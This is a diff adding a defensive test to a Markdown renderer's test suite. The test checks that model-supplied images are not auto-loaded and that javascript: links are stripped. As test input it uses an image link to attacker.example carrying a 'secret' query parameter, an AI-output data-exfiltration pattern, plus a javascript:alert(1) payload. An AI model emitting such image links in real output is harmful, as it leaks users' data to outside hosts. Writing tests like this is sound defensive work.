@@ -161,3 +161,15 @@ test("keeps raw HTML escaped and rejects unsafe Markdown and TeX links", () => {
   assert.doesNotMatch(html, /<script|href="javascript:|class="injected"/);
   assert.match(html, /&lt;script&gt;/);
 });
+
+test("never auto-loads model-supplied images", () => {
+  const html = render(
+    "![leak](https://attacker.example/x?q=secret) ![](javascript:alert(1))",
+  );
+  assert.doesNotMatch(html, /<img/);
+  assert.match(
+    html,
+    /<a href="https:\/\/attacker\.example\/x\?q=secret"[^>]*>\[图片：leak\]<\/a>/,
+  );
+  assert.doesNotMatch(html, /javascript:/);
+});
